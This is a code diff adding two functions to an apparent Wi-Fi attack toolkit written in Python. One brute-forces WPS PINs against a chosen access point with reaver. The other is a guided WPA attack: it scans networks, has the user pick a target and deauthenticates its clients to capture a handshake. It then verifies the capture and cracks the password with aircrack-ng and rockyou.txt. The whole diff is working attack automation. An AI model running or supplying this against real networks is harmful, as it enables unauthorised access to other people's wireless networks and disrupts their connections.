@@ -460,6 +460,130 @@ def generate_report():
     pause()
 
 
+def wps_pin_dictionary():
+    """Try a list of WPS PINs against an AP with reaver, one PIN at a time."""
+    if not ensure_tools("reaver"):
+        return
+    interface = ask_nonempty("\nEnter the monitor interface (e.g. wlan0mon): ")
+    bssid = ask_nonempty("Enter the BSSID of the target AP: ")
+    pinfile = ask_nonempty("Enter the path of the PIN list file: ")
+    if not os.path.exists(pinfile):
+        print(RED + "[!] File not found: %s" % pinfile + RESET)
+        pause()
+        return
+    with open(pinfile, encoding="utf-8", errors="replace") as fh:
+        pins = report.parse_pin_list(fh.read())
+    if not pins:
+        print(RED + "[!] No valid PINs found in %s" % pinfile + RESET)
+        pause()
+        return
+
+    print(GREEN + "\n[+] Loaded %d PIN(s). Press CTRL+C to stop early.\n"
+          % len(pins) + RESET)
+    for index, pin in enumerate(pins, 1):
+        print(YELLOW + "[%d/%d] Trying PIN %s ..." % (index, len(pins), pin)
+              + RESET)
+        rc = run("reaver -i {} -b {} -p {} -vv".format(
+            shlex.quote(interface), shlex.quote(bssid), shlex.quote(pin)))
+        # reaver exits 0 when it recovers the PSK; keep going otherwise.
+        if rc == 0:
+            print(GREEN + "[+] reaver reported success with PIN %s" % pin
+                  + RESET)
+            log_result("WPS PIN success %s on %s" % (pin, bssid))
+            pause()
+            return
+    print(YELLOW + "\n[!] No PIN from the list succeeded." + RESET)
+    log_result("WPS PIN dictionary exhausted on %s (%d pins)"
+               % (bssid, len(pins)))
+    pause()
+
+
+def guided_attack():
+    """Guided WPA workflow: scan -> pick target -> capture -> verify -> crack."""
+    if not ensure_tools("airodump-ng", "aireplay-ng", "aircrack-ng"):
+        return
+    interface = ask_nonempty("\nEnter the monitor interface (e.g. wlan0mon): ")
+
+    # Step 1: scan and save to a CSV we can parse.
+    prefix = os.path.join(config.PROJECT_ROOT, "guided_scan")
+    print("\n[1/5] Scanning. Press CTRL+C when you see the target.\n")
+    run("sleep 2")
+    run("airodump-ng {} -w {} --output-format csv".format(
+        shlex.quote(interface), shlex.quote(prefix)))
+
+    csv_path = prefix + "-01.csv"
+    if not os.path.exists(csv_path):
+        print(RED + "[!] Scan produced no CSV (%s)." % csv_path + RESET)
+        pause()
+        return
+    with open(csv_path, encoding="utf-8", errors="replace") as fh:
+        aps = report.sort_by_power(report.parse_airodump_csv(fh.read()))
+    if not aps:
+        print(RED + "[!] No access points found in the scan." + RESET)
+        pause()
+        return
+
+    # Step 2: show the parsed results and let the user pick a target.
+    print("\n[2/5] Networks found (strongest first):\n")
+    for i, ap in enumerate(aps, 1):
+        print("  %2d) %-19s ch%-3s %-6s %sdBm  %s" % (
+            i, ap["bssid"], ap["channel"], ap["privacy"],
+            ap["power"], ap["essid"] or "<hidden>"))
+    pick = ask_int("\nPick a target number: ", 1, len(aps))
+    target = aps[pick - 1]
+    bssid = target["bssid"]
+    channel = target["channel"]
+
+    # Step 3: capture a handshake with a deauth to speed it up.
+    cap_prefix = os.path.join(config.PROJECT_ROOT, "guided_handshake")
+    print("\n[3/5] Capturing handshake for %s. Press CTRL+C once captured.\n"
+          % bssid)
+    run("sleep 2")
+    run(("airodump-ng {iface} --bssid {bssid} -c {ch} -w {out} | "
+         "xterm -e aireplay-ng -0 5 -a {bssid} {iface}").format(
+        iface=shlex.quote(interface), bssid=shlex.quote(bssid),
+        ch=shlex.quote(str(channel)), out=shlex.quote(cap_prefix)))
+
+    cap_file = cap_prefix + "-01.cap"
+    if not os.path.exists(cap_file):
+        print(RED + "[!] No capture file (%s)." % cap_file + RESET)
+        pause()
+        return
+
+    # Step 4: verify the handshake is usable.
+    print("\n[4/5] Verifying the capture ...\n")
+    try:
+        proc = subprocess.run(
+            ["aircrack-ng", cap_file],
+            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+            text=True, timeout=120,
+        )
+        ok = "1 handshake" in proc.stdout or "handshake)" in proc.stdout
+    except (subprocess.SubprocessError, OSError) as exc:
+        print(RED + "[!] Verification failed: %s" % exc + RESET)
+        pause()
+        return
+    if not ok:
+        print(YELLOW + "[!] No usable handshake captured. Try again." + RESET)
+        log_result("guided: handshake MISSING for %s" % bssid)
+        pause()
+        return
+    print(GREEN + "[+] Handshake looks good." + RESET)
+
+    # Step 5: crack it with rockyou if available.
+    if not os.path.exists(ROCKYOU):
+        print(YELLOW + "\n[5/5] rockyou.txt not found; capture saved at %s. "
+              "Crack it with menu 6/7/13." % cap_file + RESET)
+        log_result("guided: handshake OK for %s, saved %s" % (bssid, cap_file))
+        pause()
+        return
+    print("\n[5/5] Cracking with rockyou.txt. Press CTRL+C to stop.\n")
+    run("aircrack-ng {} -w {}".format(
+        shlex.quote(cap_file), shlex.quote(ROCKYOU)))
+    log_result("guided: rockyou crack attempt on %s (%s)" % (bssid, cap_file))
+    pause()
+
+
 def about():
     clear()
     print("""
